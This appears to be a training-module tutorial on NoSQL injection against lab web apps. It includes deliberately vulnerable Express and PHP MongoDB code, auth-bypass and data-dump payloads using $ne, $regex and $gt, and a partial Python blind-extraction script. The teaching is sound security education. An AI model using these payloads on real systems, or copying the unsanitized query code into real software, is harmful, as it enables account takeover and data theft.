+<h2 id="section-2-h2-1" class="anchored">What is NoSQL Injection?</h2>
+<p>When <code>user input</code> is incorporated into a NoSQL query <code>without being properly sanitized</code> first, <code>NoSQL injection</code> may occur. If an attacker can control part of the query, they may subvert the logic and get the server to carry out <code>unintended actions / return unintended results</code>. Since NoSQL has no standardized query language like SQL <a href="https://www.iso.org/obp/ui/#iso:std:iso-iec:9075:-1:ed-5:v1:en" target="_blank" rel="noopener noreferrer">does</a>, NoSQL injection attacks look different in the various NoSQL implementation.</p>
+<hr>
+<h2 id="section-2-h2-2" class="anchored">Scenario (Node.JS)</h2>
+<p>Let's imagine an <code>Express / Node.JS</code> webserver that uses <code>MongoDB</code> to store its user's information. This server has the endpoint <code>/api/v1/getUser</code>, which allows you to retrieve a user's information from their username.</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript"><span class="hljs-comment">// Express is a Web-Framework for Node.JS</span>
+<span class="hljs-keyword">const</span> express = <span class="hljs-built_in">require</span>(<span class="hljs-string">'express'</span>);
+<span class="hljs-keyword">const</span> app = <span class="hljs-title function_">express</span>();
+app.<span class="hljs-title function_">use</span>(express.<span class="hljs-title function_">json</span>()); <span class="hljs-comment">// Tell Express to accept JSON request bodies</span>
+
+<span class="hljs-comment">// MongoDB driver for Node.JS and the connection string</span>
+<span class="hljs-comment">// for our local MongoDB database</span>
+<span class="hljs-keyword">const</span> {<span class="hljs-title class_">MongoClient</span>} = <span class="hljs-built_in">require</span>(<span class="hljs-string">'mongodb'</span>);
+<span class="hljs-keyword">const</span> uri = <span class="hljs-string">"mongodb://127.0.0.1:27017/test"</span>;
+<span class="hljs-keyword">const</span> client = <span class="hljs-keyword">new</span> <span class="hljs-title class_">MongoClient</span>(uri);
+
+<span class="hljs-comment">// POST /api/v1/getUser</span>
+<span class="hljs-comment">// Input (JSON): {"username": &lt;username&gt;}</span>
+<span class="hljs-comment">// Returns: User details where username=&lt;username&gt;</span>
+app.<span class="hljs-title function_">post</span>(<span class="hljs-string">'/api/v1/getUser'</span>, <span class="hljs-function">(<span class="hljs-params">req, res</span>) =&gt;</span> {
+    client.<span class="hljs-title function_">connect</span>(<span class="hljs-keyword">function</span>(<span class="hljs-params">_, con</span>) {
+        <span class="hljs-keyword">const</span> cursor = con
+            .<span class="hljs-title function_">db</span>(<span class="hljs-string">"example"</span>)
+            .<span class="hljs-title function_">collection</span>(<span class="hljs-string">"users"</span>)
+            .<span class="hljs-title function_">find</span>({<span class="hljs-attr">username</span>: req.<span class="hljs-property">body</span>[<span class="hljs-string">'username'</span>]});
+        cursor.<span class="hljs-title function_">toArray</span>(<span class="hljs-keyword">function</span>(<span class="hljs-params">_, result</span>) {
+            res.<span class="hljs-title function_">send</span>(result);
+        });
+    });
+});
+
+<span class="hljs-comment">// Tell Express to start our server and listen on port 3000</span>
+app.<span class="hljs-title function_">listen</span>(<span class="hljs-number">3000</span>, <span class="hljs-function">() =&gt;</span> {
+  <span class="hljs-variable language_">console</span>.<span class="hljs-title function_">log</span>(<span class="hljs-string">`Listening...`</span>);
+});
+</code></pre></div><div class="card bg-light">
+    <div class="card-body">
+        <p class="mb-0">Note: In <a href="https://restfulapi.net/http-methods/" target="_blank" rel="noopener noreferrer">practice</a> this would likely be a GET request like <code>/api/v1/getUser/&lt;username&gt;</code>, but for the sake of simplicity it is a POST here.</p>
+    </div>
+</div>
+<p>The intended use of this endpoint looks like this:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">curl -s -X POST http://127.0.0.1:3000/api/v1/getUser -H 'Content-Type: application/json' -d '{"username": "gerald1992"}' | jq
+
+[
+  {
+    "_id": "63667326b7417b004543513a",
+    "username": "gerald1992",
+    "password": "0f626d75b12f77ede3822843320ed7eb",
+    "role": 1,
+    "email": "g.sanchez@yahoo.com"
+  }
+]
+</code></pre></div><p>We posted the <code>/api/v1/getUser</code> endpoint with the body <code>{"username": "gerald1992"}</code>, and the server used that to generate the full query <code>db.users.find({username: "gerald1992"})</code> and returned the results to us.</p>
+<p>The problem is that the server blindly uses whatever we give it as the username query without any filters or checks. Below is an example of code that is vulnerable to <code>NoSQL injection</code>:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">...
+.<span class="hljs-title function_">find</span>({<span class="hljs-attr">username</span>: req.<span class="hljs-property">body</span>[<span class="hljs-string">'username'</span>]});
+...
+</code></pre></div><p>A simple example of exploiting this injection vulnerability is using the <code>$regex</code> operator described in the previous section to coerce the server into returning the information of all users (whose usernames match <code>/.*/</code>), like this:</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">curl -s -X POST http://127.0.0.1:3000/api/v1/getUser -H 'Content-Type: application/json' -d '{"username": {"$regex": ".*"}}' | jq
+
+[
+  {
+    "_id": "63667302b7417b0045435139",
+    "username": "bmdyy",
+    "password": "f25a2fc72690b780b2a14e140ef6a9e0",
+    "role": 0,
+    "email": "football55@gmail.com"
+  },
+  {
+    "_id": "63667326b7417b004543513a",
+    "username": "gerald1992",
+    "password": "0f626d75b12f77ede3822843320ed7eb",
+    "role": 1,
+    "email": "g.sanchez@yahoo.com"
+  }
+]
+</code></pre></div><hr>
+<h2 id="section-2-h2-3" class="anchored">Types of NoSQL Injection</h2>
+<p>If you are familiar with SQL injection, then you will already be familiar with the various classes of injections that we may encounter:</p>
+<ul>
+<li><code>In-Band</code>: When the attacker can use the same channel of communication to exploit a NoSQL injection and receive the results. The scenario from above is an example of this.</li>
+<li><code>Blind</code>: This is when the attacker does not receive any direct results from the NoSQL injection, but they can infer results based on how the server responds.</li>
+<li><code>Boolean</code>: Boolean-based is a subclass of blind injections, which is a technique where attackers can force the server to evaluate a query and return one result or the other if it is True or False.</li>
+<li><code>Time-Based</code>: Time-based is the other subclass of blind injections, which is when attackers make the server wait for a specific amount of time before responding, usually to indicate if the query is evaluated as True or False.</li>
+</ul>
+<hr>
+<h2 id="section-2-h2-4" class="anchored">Moving On</h2>
+<p>With the basics of NoSQL injection explained, let's move on to some more in-depth examples.</p>
+</div></section>
+<section class="lesson" id="section-3" data-section="3"><div class="lesson-kicker">Bagian 03</div><h1>Bypassing Authentication<a class="anchor" href="#section-3" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-3-h2-1" class="anchored">MangoMail</h2>
+<p>In this section, we will cover <code>MangoMail</code>. This web application is vulnerable to an <code>authentication bypass</code>.</p>
+<p>There is a login portal on the webpage and nothing else; presumably, this is an internal webmail service.</p>
+<p><img class="md-image" src="../../assets/media/21/21484990a58d0a0a.webp" alt="MangoMail employee login portal with email and password fields, and a 'Log in' button." width="1142" height="536" loading="lazy" decoding="async" data-full="../../assets/media/21/21484990a58d0a0a.webp" data-caption="MangoMail employee login portal with email and password fields, and a 'Log in' button."></p>
+<p>We will fill out the form with test data and intercept the request with BurpSuite. It is assumed that you are already familiar with this process.</p>
+<p><img class="md-image" src="../../assets/media/7a/7a3d029ad3a7cf7e.webp" alt="HTTP request details in a network intercept tool, showing headers and email-password parameters." width="776" height="406" loading="lazy" decoding="async" data-full="../../assets/media/7a/7a3d029ad3a7cf7e.webp" data-caption="HTTP request details in a network intercept tool, showing headers and email-password parameters."></p>
+<p>In the POST request, we see the URL-encoded parameters <code>email</code> and <code>password</code>, which were filled out with test data. Unsurprisingly, this login attempt fails.</p>
+<p>On the <code>server-side</code>, the authentication function these parameters are being passed to looks like this:</p>
+<div class="code-block"><div class="code-head"><span>php</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-php">...
+<span class="hljs-keyword">if</span> (<span class="hljs-variable">$_SERVER</span>[<span class="hljs-string">'REQUEST_METHOD'</span>] === <span class="hljs-string">"POST"</span>):
+    <span class="hljs-keyword">if</span> (!<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'email'</span>])) <span class="hljs-keyword">die</span>(<span class="hljs-string">"Missing `email` parameter"</span>);
+    <span class="hljs-keyword">if</span> (!<span class="hljs-keyword">isset</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'password'</span>])) <span class="hljs-keyword">die</span>(<span class="hljs-string">"Missing `password` parameter"</span>);
+    <span class="hljs-keyword">if</span> (<span class="hljs-keyword">empty</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'email'</span>])) <span class="hljs-keyword">die</span>(<span class="hljs-string">"`email` can not be empty"</span>);
+    <span class="hljs-keyword">if</span> (<span class="hljs-keyword">empty</span>(<span class="hljs-variable">$_POST</span>[<span class="hljs-string">'password'</span>])) <span class="hljs-keyword">die</span>(<span class="hljs-string">"`password` can not be empty"</span>);
+
+    <span class="hljs-variable">$manager</span> = <span class="hljs-keyword">new</span> MongoDB\Driver\<span class="hljs-title function_ invoke__">Manager</span>(<span class="hljs-string">"mongodb://127.0.0.1:27017"</span>);
+    <span class="hljs-variable">$query</span> = <span class="hljs-keyword">new</span> MongoDB\Driver\<span class="hljs-title function_ invoke__">Query</span>(<span class="hljs-keyword">array</span>(<span class="hljs-string">"email"</span> =&gt; <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'email'</span>], <span class="hljs-string">"password"</span> =&gt; <span class="hljs-variable">$_POST</span>[<span class="hljs-string">'password'</span>]));
+    <span class="hljs-variable">$cursor</span> = <span class="hljs-variable">$manager</span>-&gt;<span class="hljs-title function_ invoke__">executeQuery</span>(<span class="hljs-string">'mangomail.users'</span>, <span class="hljs-variable">$query</span>);
+        
+    <span class="hljs-keyword">if</span> (<span class="hljs-title function_ invoke__">count</span>(<span class="hljs-variable">$cursor</span>-&gt;<span class="hljs-title function_ invoke__">toArray</span>()) &gt; <span class="hljs-number">0</span>) {
+        ...
+</code></pre></div><p>We can see that the server checks if <code>email</code> and <code>password</code> are both given and non-empty before doing anything with them. Once that is verified, it connects to a MongoDB instance running locally and then queries <code>mangomail</code> to see if there is a user with the given pair of <code>email</code> and <code>password</code>, like so:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">db.<span class="hljs-property">users</span>.<span class="hljs-title function_">find</span>({
+    <span class="hljs-attr">email</span>: <span class="hljs-string">"&lt;email&gt;"</span>,
+    <span class="hljs-attr">password</span>: <span class="hljs-string">"&lt;password&gt;"</span>
+});
+</code></pre></div><p>The problem is that both <code>email</code> and <code>password</code> are user-controlled inputs, which are passed <code>unsanitized</code> into a MongoDB <code>query</code>. This means we (as attackers) can take <code>control</code> of the query.</p>
+<p>Many query operators were introduced in the first section of this module, and you may already have an idea of how to manipulate this query. For now, we want this query to return a match on any document because this will result in us being authenticated as whoever it matched. A straightforward way to do this would be to use the <code>$ne</code> query operator on both <code>email</code> and <code>password</code> to match values that are <code>not equal</code> to something we know doesn't exist. To put it in words, we want a query that matches <code>email is not equal to 'test@test.com', and the password is not equal to 'test'</code>.</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">db.<span class="hljs-property">users</span>.<span class="hljs-title function_">find</span>({
+    <span class="hljs-attr">email</span>: {<span class="hljs-attr">$ne</span>: <span class="hljs-string">"test@test.com"</span>},
+    <span class="hljs-attr">password</span>: {<span class="hljs-attr">$ne</span>: <span class="hljs-string">"test"</span>}
+});
+</code></pre></div><p>Since <code>email</code> and <code>password</code> are being passed as URL-encoded parameters, we can't just pass JSON objects; we need to change the syntax slightly. When passing URL-encoded parameters to PHP, <code>param[$op]=val</code> is the same as <code>param: {$op: val}</code> so we will try to bypass authentication with <code>email[$ne]=test@test.com</code> and <code>password[$ne]=test</code></p>
+<p><img class="md-image" src="../../assets/media/fe/fef1e5f5138d301f.webp" alt="HTTP request in a network tool, showing headers and highlighted email-password parameters with placeholders." width="777" height="416" loading="lazy" decoding="async" data-full="../../assets/media/fe/fef1e5f5138d301f.webp" data-caption="HTTP request in a network tool, showing headers and highlighted email-password parameters with placeholders."></p>
+<p>Knowing that <code>test@test.com:test</code> didn't log us in and are therefore invalid credentials, this should match some document in the <code>users</code> collection.</p>
+<p>When we update the form parameters and forward the request, we should see that we <code>successfully bypassed authentication</code>.</p>
+<p><img class="md-image" src="../../assets/media/06/069f5950443ccdb6.webp" alt="Text box with 'HTB' and redacted content on a sky background." width="1139" height="352" loading="lazy" decoding="async" data-full="../../assets/media/06/069f5950443ccdb6.webp" data-caption="Text box with 'HTB' and redacted content on a sky background."></p>
+<hr>
+<h2 id="section-3-h2-2" class="anchored">Alternative Queries</h2>
+<p>Although <code>$ne</code> on both parameters worked to bypass authentication, it is always helpful to have alternatives just in case. One example would be to use the <code>$regex</code> query parameter on both fields to match <code>/.*/</code>, which means any character repeated 0 or more times and therefore matches everything.</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">db.<span class="hljs-property">users</span>.<span class="hljs-title function_">find</span>({
+    <span class="hljs-attr">email</span>: {<span class="hljs-attr">$regex</span>: <span class="hljs-regexp">/.*/</span>},
+    <span class="hljs-attr">password</span>: {<span class="hljs-attr">$regex</span>: <span class="hljs-regexp">/.*/</span>}
+});
+</code></pre></div><p>We can adapt this to the URL-encoded form, re-send the request, and we will bypass authentication again.</p>
+<p><img class="md-image" src="../../assets/media/40/406edd7f8696b27f.webp" alt="HTTP request in a network tool, showing headers and highlighted email-password parameters with regex placeholders." width="777" height="411" loading="lazy" decoding="async" data-full="../../assets/media/40/406edd7f8696b27f.webp" data-caption="HTTP request in a network tool, showing headers and highlighted email-password parameters with regex placeholders."></p>
+<p>Some other payloads that would work are:</p>
+<ul>
+<li><code>email=admin%40mangomail.com&amp;password[$ne]=x</code>: This assumes we know the admin's email and we wanted to target them directly</li>
+<li><code>email[$gt]=&amp;password[$gt]=</code>: Any string is 'greater than' an empty string</li>
+<li><code>email[$gte]=&amp;password[$gte]=</code>: Same logic as above</li>
+</ul>
+<p>Aside from this, you can mix and match operators to achieve the same effect. Taking a bit of time to understand query operators better will be helpful when you try to exploit NoSQL injection in the wild.</p>
+</div></section>
+<section class="lesson" id="section-4" data-section="4"><div class="lesson-kicker">Bagian 04</div><h1>In-Band Data Extraction<a class="anchor" href="#section-4" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-4-h2-1" class="anchored">Theory</h2>
+<p>In <code>traditional SQL databases</code>, in-band data extraction vulnerabilities can often lead to the entire database being exfiltrated. In <code>MongoDB</code>, however, since it is a <code>non-relational</code> database and queries are performed on <code>specific collections</code>, attacks are (usually) limited to the collection the injection applies to.</p>
+<hr>
+<h2 id="section-4-h2-2" class="anchored">MangoSearch</h2>
+<p>In this section, we will take a look at <code>MangoSearch</code>. This application is vulnerable to <code>in-band data extraction</code>.</p>
+<p>The website itself is very basic:
+A quote from Wikipedia.
+An image of a Mango.
+A search area where you can find facts about the various types of mangoes.</p>
+<p><img class="md-image" src="../../assets/media/f5/f5f61a62727660ba.webp" alt="MangoSearch page with mango information, an image of a mango on a tree, and a search bar." width="1142" height="835" loading="lazy" decoding="async" data-full="../../assets/media/f5/f5f61a62727660ba.webp" data-caption="MangoSearch page with mango information, an image of a mango on a tree, and a search bar."></p>
+<p>We can try searching one of the recommended types to see what request is sent and what sort of information is returned.</p>
+<p><img class="md-image" src="../../assets/media/08/088748dcd0a563e4.webp" alt="Search results for 'Keitt' mango: dark to medium green, sometimes pink blush, from Mexico, Ecuador, Brazil, USA." width="1142" height="175" loading="lazy" decoding="async" data-full="../../assets/media/08/088748dcd0a563e4.webp" data-caption="Search results for 'Keitt' mango: dark to medium green, sometimes pink blush, from Mexico, Ecuador, Brazil, USA."></p>
+<p>We can see that the search form sends a GET request where the search query is passed in the URL as <code>?q=&lt;search term&gt;</code>. Similarly to the previous section, this is URL-encoded data, so keep in mind that any NoSQL queries we want to use will have to be formatted like <code>param[$op]=val</code>.</p>
+<p>On the server side, the request being made will likely query the database to find documents that have a <code>name</code> matching <code>$_GET['q']</code>, like this:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">db.<span class="hljs-property">types</span>.<span class="hljs-title function_">find</span>({
+    <span class="hljs-attr">name</span>: $_GET[<span class="hljs-string">'q'</span>]
+});
+</code></pre></div><p>We want to list out information for <code>all</code> types in the collection, and assuming our assumption of how the back-end handles our input is correct, we can use a RegEx query that will match everything like this:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">db.<span class="hljs-property">types</span>.<span class="hljs-title function_">find</span>({
+    <span class="hljs-attr">name</span>: {<span class="hljs-attr">$regex</span>: <span class="hljs-regexp">/.*/</span>}
+});
+</code></pre></div><p>Upon sending the new request, we should see that all mango types and their corresponding facts are listed.</p>
+<p><img class="md-image" src="../../assets/media/56/562abe8ac9b99607.webp" alt="Search results for mango varieties: Honey, Francis, Haden, Keitt, with colors and countries. Some content redacted." width="1141" height="317" loading="lazy" decoding="async" data-full="../../assets/media/56/562abe8ac9b99607.webp" data-caption="Search results for mango varieties: Honey, Francis, Haden, Keitt, with colors and countries. Some content redacted."></p>
+<hr>
+<h2 id="section-4-h2-3" class="anchored">Alternative Queries</h2>
+<ul>
+<li><code>name: {$ne: 'doesntExist'}</code>: Assuming <code>doesntExist</code> doesn't match any documents' names, this will match all documents.</li>
+<li><code>name: {$gt: ''}</code>: This matches all documents whose name is 'bigger' than an empty string.</li>
+<li><code>name: {$gte: ''}</code>: This matches all documents whose name is 'bigger or equal to' an empty string.</li>
+<li><code>name: {$lt: '~'}</code>: This compares the first character of <code>name</code> to a Tilde character and matches if it is 'less'. This will not always work, but it works in this case because Tilde is the <a href="https://www.asciitable.com/" target="_blank" rel="noopener noreferrer">largest printable ASCII value</a>, and we know that all names in the collection are composed of ASCII characters.</li>
+<li><code>name: {$lte: '~'}</code>: Same logic as above, except it additionally matches documents whose names start with <code>~</code>.</li>
+</ul>
+</div></section>
+<section class="lesson" id="section-5" data-section="5"><div class="lesson-kicker">Bagian 05</div><h1>Blind Data Extraction<a class="anchor" href="#section-5" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-5-h2-1" class="anchored">MangoPost</h2>
+<p>In the following two sections, we will look at <code>MangoPost</code>. This website is vulnerable to <code>blind NoSQL injection</code>, which we will leverage to extract data.</p>
+<p>The webpage is a simple package tracking application where you can enter a tracking number and get information about the shipment.</p>
+<p><img class="md-image" src="../../assets/media/2d/2d27b6f6fa5e28c2.webp" alt="MangoPost Track &amp; Trace page with tracking number input, check button, and navigation menu." width="1142" height="556" loading="lazy" decoding="async" data-full="../../assets/media/2d/2d27b6f6fa5e28c2.webp" data-caption="MangoPost Track &amp; Trace page with tracking number input, check button, and navigation menu."></p>
+<p>We can search for a known tracking number (<code>32A766??</code>) and intercept to request to see what is sent to the server and what sort of information we receive.</p>
+<p><img class="md-image" src="../../assets/media/ea/ea02e1a0774704a3.webp" alt="Track &amp; Trace page with tracking number input, check button, and delivery details. Some content redacted." width="1135" height="402" loading="lazy" decoding="async" data-full="../../assets/media/ea/ea02e1a0774704a3.webp" data-caption="Track &amp; Trace page with tracking number input, check button, and delivery details. Some content redacted."></p>
+<p>The request sends the <code>trackingNum</code> that we inputted and nothing else. The fact that a JSON object is sent and not URL-encoded data like in the previous two examples is worth noting down.</p>
+<p><img class="md-image" src="../../assets/media/c5/c51027245001a1ea.webp" alt="HTTP request in a network tool, showing headers and JSON with tracking number. Some content redacted." width="691" height="410" loading="lazy" decoding="async" data-full="../../assets/media/c5/c51027245001a1ea.webp" data-caption="HTTP request in a network tool, showing headers and JSON with tracking number. Some content redacted."></p>
+<p>You may notice that the page does not refresh or redirect anywhere when the form is submitted. This is because of a <code>JavaScript</code> script in the page, which converts the form data into a <code>JSON</code> object, sends a POST request with <code>XMLHttpRequest</code>, and then updates the <code>tr-info</code> element in the page. We can view it by pressing <code>CTRL-U</code> or going to <code>view-source:http://SERVER_IP:PORT/index.php</code></p>
+<p><img class="md-image" src="../../assets/media/fa/faebd95fa085d738.webp" alt="HTML code with a form for tracking number input and highlighted JavaScript for form submission handling." width="756" height="535" loading="lazy" decoding="async" data-full="../../assets/media/fa/faebd95fa085d738.webp" data-caption="HTML code with a form for tracking number input and highlighted JavaScript for form submission handling."></p>
+
+<p>Knowing that <code>trackingNum</code> is the only piece of information we send when looking up packages, we can assume the query being run on the back end looks something like this:</p>
+<div class="code-block"><div class="code-head"><span>javascript</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-javascript">db.<span class="hljs-property">tracking</span>.<span class="hljs-title function_">find</span>({
+    <span class="hljs-attr">trackingNum</span>: <span class="language-xml"><span class="hljs-tag">&lt;<span class="hljs-name">trackingNum</span> <span class="hljs-attr">from</span> <span class="hljs-attr">JSON</span>&gt;</span>
+});
+</span></code></pre></div><p>The NoSQL injection here should already be clear. We can use techniques we already covered to return tracking information for <code>some</code> package.</p>
+<p>For this section, however, we are interested in finding out what the <code>trackingNum</code> is. We can not find this out directly since <code>trackingNum</code> is not included in the information returned to us. What we can do, though, is send a series of "true/false" requests that the server will evaluate for us.</p>
+<p>So, for example, we can ask the server if there is a <code>trackingNum</code> that matches <code>$ne: 'x'</code>, and the server responds with package info.</p>
+<p><img class="md-image" src="../../assets/media/7f/7fb1054294eadbf0.webp" alt="Network tool showing HTTP request with JSON tracking number and response with delivery details. Some content redacted." width="1233" height="439" loading="lazy" decoding="async" data-full="../../assets/media/7f/7fb1054294eadbf0.webp" data-caption="Network tool showing HTTP request with JSON tracking number and response with delivery details. Some content redacted."></p>
+<p>Likewise, we can ask the server if there is a <code>trackingNum</code> that matches <code>$eq: 'x'</code>, and as expected, the server will tell us there is no such package.</p>
+<p><img class="md-image" src="../../assets/media/e0/e0de394d7157c894.webp" alt="Network tool showing HTTP request with JSON tracking number and response indicating the tracking number does not exist. Some content redacted." width="1228" height="438" loading="lazy" decoding="async" data-full="../../assets/media/e0/e0de394d7157c894.webp" data-caption="Network tool showing HTTP request with JSON tracking number and response indicating the tracking number does not exist. Some content redacted."></p>
+<p>At this point, we know that we can ask the server if there is a <code>trackingNum</code> that matches some arbitrary query we provide, and it will essentially tell us yes or no. We call this an <code>oracle</code>. We can not get the information we want directly (<code>trackingNum</code>), but we can supply arbitrary queries using the server's responses to leak the information indirectly.</p>
+<h4>Leaking Franz's Tracking Number</h4>
+<p>Earlier in this section, we used the tracking number <code>32A766??</code>. Let's look at how we could leak this number if we didn't know it.</p>
+<p>For our first query, we can send <code>{"trackingNum":{"$regex":"^.*"}}</code>, and it will match all documents. The one returned to us is addressed to <code>Franz Pflaumenbaum</code>. There could be multiple packages in the collection, so to make sure we are leaking information from the same package we will be looking for <code>Franz Pflaumenbaum</code> in the server's response to make sure we are targeting the correct package.</p>
+<p><img class="md-image" src="../../assets/media/a5/a5a53d68b56f0a83.webp" alt="Network tool showing HTTP request with JSON tracking number using regex, and response with delivery details. Some content redacted." width="1220" height="455" loading="lazy" decoding="async" data-full="../../assets/media/a5/a5a53d68b56f0a83.webp" data-caption="Network tool showing HTTP request with JSON tracking number using regex, and response with delivery details. Some content redacted."></p>
+<p>For our next query, we will send <code>{"trackingNum":{"$regex":"^0.*"}}</code> to try and see if the <code>trackingNum</code> starts with a <code>0</code>. This returns <code>This tracking number does not exist</code>, which means that there are no tracking numbers in the collection that start with 0, so we can count that out.</p>
+<p>Next, we will repeat this with <code>1</code>, <code>2</code> until we get to <code>{"trackingNum":{"$regex":"^3.*"}}</code>, which returns Franz's package info. Now we know that his tracking number starts with a <code>3</code>.</p>
+<p><img class="md-image" src="../../assets/media/2d/2deb06da60d69bf2.webp" alt="Network tool showing HTTP request with JSON tracking number using regex, and response with delivery details. Some content redacted." width="1229" height="467" loading="lazy" decoding="async" data-full="../../assets/media/2d/2deb06da60d69bf2.webp" data-caption="Network tool showing HTTP request with JSON tracking number using regex, and response with delivery details. Some content redacted."></p>
+<p>Let's move on to the second digit. The request <code>{"trackingNum":{"$regex":"^30.*"}}</code> returns <code>This tracking number does not exist</code>, so we know the second digit is not a <code>0</code>, but we can keep trying characters until we get to <code>{"trackingNum":{"$regex":"^32.*"}}</code> which does return Franz's package information meaning the next character in his <code>trackingNum</code> is a <code>2</code>.</p>
+<p><img class="md-image" src="../../assets/media/2c/2c6a83b6dd6fb173.webp" alt="Network tool showing HTTP request with JSON tracking number using regex, and response with delivery details. Some content redacted." width="1227" height="439" loading="lazy" decoding="async" data-full="../../assets/media/2c/2c6a83b6dd6fb173.webp" data-caption="Network tool showing HTTP request with JSON tracking number using regex, and response with delivery details. Some content redacted."></p>
+<p>We can continue this process until the entire package number is dumped. Note that the package number does not only contain numbers but letters also. A dollar sign (<code>$</code>) is appended to the regular expression to mark the end of a string, so in this case, we can verify the entire <code>trackingNum</code> has been dumped.</p>
+<p><img class="md-image" src="../../assets/media/71/7121ca54db1b0340.webp" alt="Network tool showing HTTP request with JSON tracking number using regex, and response with delivery details. Some content redacted." width="1224" height="434" loading="lazy" decoding="async" data-full="../../assets/media/71/7121ca54db1b0340.webp" data-caption="Network tool showing HTTP request with JSON tracking number using regex, and response with delivery details. Some content redacted."></p>
+</div></section>
+<section class="lesson" id="section-6" data-section="6"><div class="lesson-kicker">Bagian 06</div><h1>Automating Blind Data Extraction<a class="anchor" href="#section-6" aria-label="Tautan ke bagian ini">#</a></h1><div class="lesson-body"><hr>
+<h2 id="section-6-h2-1" class="anchored">Scenario</h2>
+<p>Manually extracting data via blind injection gets tedious very quickly. Luckily, it is very easily automated, so let's do that.</p>
+<p>We've already dumped the <code>trackingNum</code> for Franz's package, so we will use a new target for this section. There is a package addressed to <code>bmdyy</code> with the tracking number <code>HTB{...</code>  that we will dump.</p>
+<p><img class="md-image" src="../../assets/media/f8/f8ade48117788b3b.webp" alt="Network tool showing HTTP request with JSON tracking number using regex, and response with delivery details. Some content redacted." width="1225" height="436" loading="lazy" decoding="async" data-full="../../assets/media/f8/f8ade48117788b3b.webp" data-caption="Network tool showing HTTP request with JSON tracking number using regex, and response with delivery details. Some content redacted."></p>
+<p>If you already know a bit of Python(3) that's super, but this section should be simple enough to understand even if you don't.</p>
+<hr>
+<h2 id="section-6-h2-2" class="anchored">Developing the Script</h2>
+<p>The first thing we will do is create a function for querying the <code>'oracle'</code>.</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-keyword">import</span> requests
+<span class="hljs-keyword">import</span> json
+
+<span class="hljs-comment"># Oracle</span>
+<span class="hljs-keyword">def</span> <span class="hljs-title function_">oracle</span>(<span class="hljs-params">t</span>):
+    r = requests.<span class="hljs-title function_ invoke__">post</span>(
+        <span class="hljs-string">"http://127.0.0.1/index.php"</span>,
+        headers = {<span class="hljs-string">"Content-Type"</span>: <span class="hljs-string">"application/json"</span>},
+        data = json.<span class="hljs-title function_ invoke__">dumps</span>({<span class="hljs-string">"trackingNum"</span>: t})
+    )
+    <span class="hljs-keyword">return</span> <span class="hljs-string">"bmdyy"</span> <span class="hljs-keyword">in</span> r.<span class="hljs-property">text</span>
+</code></pre></div><p>This function will send a POST request to <code>/index.php</code> and set the value of <code>trackingNum</code> to whatever query we want. It then checks if the response contains the text <code>bmdyy</code>, which indicates our query matched our target package.</p>
+<p>We can verify if the <code>oracle</code> function works as intended with a pair of <a href="https://www.tutorialspoint.com/python3/assertions_in_python.htm" target="_blank" rel="noopener noreferrer">assert</a> statements that test known answers. In this case, we know there is no tracking number <code>X</code>, so we can verify that the oracle returns <code>False</code> when it sends a request with <code>trackingNum: "X"</code>. Furthermore, we know that there is a tracking number <code>HTB{.*</code>, so we can verify that the oracle function returns <code>True</code>.</p>
+<div class="code-block"><div class="code-head"><span>python</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-python"><span class="hljs-comment"># Make sure the oracle is functioning correctly</span>
+<span class="hljs-keyword">assert</span> (oracle(<span class="hljs-string">"X"</span>) == <span class="hljs-literal">False</span>)
+<span class="hljs-keyword">assert</span> (oracle({<span class="hljs-string">"$regex"</span>: <span class="hljs-string">"HTB{.*"</span>}) == <span class="hljs-literal">True</span>)
+</code></pre></div><p>If we run this and everything is set up correctly, there should be no output. If you have some output, then there is most likely a typo in your code (like in this example, lowercase b instead of B):</p>
+<div class="code-block"><div class="code-head"><span>shell</span><button class="copy-code" type="button" data-copy="" aria-label="Salin kode">Salin</button></div><pre><code class="hljs language-shell">python3 mangopost-exploit.py 
+
+Traceback (most recent call last):
+  File "/...SNIP.../mangopost-exploit.py", line 18, in &lt;module&gt;
+    assert (req({"$regex": "^HTb{.*"}) == True)
+AssertionError
+</code></pre></div><p>Once we have the oracle function ready and verified as working correctly, we can proceed to work on actually dumping the tracking number.</p>
